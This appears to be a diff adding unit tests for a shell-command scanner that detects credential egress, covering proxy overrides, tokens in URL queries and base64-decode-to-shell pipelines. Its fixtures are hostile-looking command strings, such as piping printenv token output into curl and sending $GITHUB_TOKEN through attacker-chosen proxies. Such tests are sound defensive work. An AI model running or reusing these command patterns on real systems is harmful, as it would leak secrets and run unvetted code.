@@ -140,3 +140,51 @@ describe('credentialEgressForCommand (#1065 Ph3)', () => {
       .toEqual({ model: 'ph2-pr1', outcome: 'resolved', effects: [] });
   });
 });
+
+describe('#1276 r1', () => {
+  const hit = (s: string) => credentialEgressForCommand(s).findings.length > 0;
+  const own = 'curl -H "$GITHUB_TOKEN" https://api.github.com';
+  it.each(['eval X_URL=value', 'declare -n ref=X_URL', 'export $V=value', 'source settings', '. settings'])('opaque %s', prefix => {
+    const req = 'curl -H "$X_TOKEN" "$X_URL"';
+    expect(hit(prefix + '; ' + req)).toBe(true);
+    expect(hit(req)).toBe(false);
+  });
+  it.each(['-x', '--proxy', '--preproxy', '--connect-to', '--resolve', '--doh-url', '--unix-socket'])('override %s', flag => {
+    expect(hit(own + ' ' + flag + ' proxy.invalid')).toBe(true);
+    expect(hit(own)).toBe(false);
+  });
+  it.each(['-U', '--proxy-user', '--proxy-header'])('recipient %s', flag => {
+    expect(hit(own.replace('-H', flag))).toBe(true);
+    expect(hit(own.replace('-H', flag).replace('GITHUB_TOKEN', 'PAGE'))).toBe(false);
+  });
+  it('proxy prefix and all stdin names', () => {
+    expect(hit('ALL_PROXY=proxy.invalid ' + own)).toBe(true);
+    expect(hit('LANG=C ' + own)).toBe(false);
+    const send = ' | curl --data @- https://api.github.com';
+    expect(hit('printenv GITHUB_TOKEN OTHER_TOKEN' + send)).toBe(true);
+    expect(hit('printenv GITHUB_TOKEN PAGE' + send)).toBe(false);
+  });
+  it('query only, not fragment or extended syntax', () => {
+    const q = 'curl https://example.invalid/?k=$DEMO_TOKEN';
+    expect(shadowEffectsForCommand(q).outcome).toBe('unresolved');
+    expect(hit(q)).toBe(true);
+    for (const other of [q.replace('k=', 'k=#'), q.replace('https', 'HTTPS'), q + '\n']) expect(hit(other)).toBe(false);
+  });
+  it('normalises after comments but preserves labels and quoted delimiters', () => {
+    for (const prefix of ["# ' <<X", 'echo #label', 'echo $((2 << 1))', "echo $'a\\'b'"])
+      expect(normaliseCommandText(prefix + "\na''b")).toBe(prefix + '\nab');
+    expect(normaliseCommandText("cat <<'A B'\nx''y\nA B\na''b")).toBe("cat <<'A B'\nx''y\nA B\nab");
+    expect(normaliseCommandText("x#label a''b")).toBe("x#label ab");
+  });
+  it('requires a linked decoder', () => {
+    const cmd = 'echo YWJjZGVm | base64 -d';
+    expect(decodedLiteralPrograms(cmd + '; sh other')).toEqual([]);
+    expect(decodedLiteralPrograms(cmd + ' | sh')).toEqual(['abcdef']);
+  });
+  it.each([' 2>&1 | sh', ' >&2 | sh', ' |\n sh'])('routing %s', tail => {
+    const src = 'python -c \'print("ok")\'';
+    const regions = [{ start: 11, end: src.length - 1, plane: 'inline' as const }];
+    expect(routedProgramSurfaces(src + tail, regions)).toEqual(['ok']);
+    expect(routedProgramSurfaces(src + tail.replace('sh', 'wc'), regions)).toEqual([]);
+  });
+});
